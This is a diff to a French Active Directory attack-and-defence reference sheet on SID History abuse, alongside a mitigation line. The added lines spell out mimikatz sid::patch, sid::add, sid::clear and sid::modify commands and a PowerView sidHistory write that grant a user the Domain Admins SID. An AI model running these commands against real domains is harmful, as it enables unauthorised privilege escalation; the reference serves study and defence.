@@ -45,5 +45,6 @@ sections:
       - "**Parade** : vider les SID History inutiles après migration, alerte sur l'attribut, filtre de SID sur les confiances."
   - titre: Outils
     points:
-      - "`addsid.py` (Impacket) — écriture par LDAPS"
-      - "mimikatz `sid::modify`"
+
+      - "Sur un DC, en SYSTEM : mimikatz `sid::patch` puis `sid::add /sam:utilisateur /new:S-1-5-21-…-512` — l'utilisateur porte désormais le SID des Domain Admins (ou d'un domaine parent) ; `sid::clear /sam:utilisateur` efface l'historique, `sid::modify /sam:… /new:…` réécrit le `objectSid` lui-même."
+      - "Par LDAPS en admin du domaine : PowerView `Set-DomainObject -Identity utilisateur -Set @{'sidHistory'='S-1-5-21-…-512'}` — certains DC exigent en plus `SeTcbPrivilege` ; Impacket n'a pas d'outil dédié (`addsid.py` n'existe pas)."
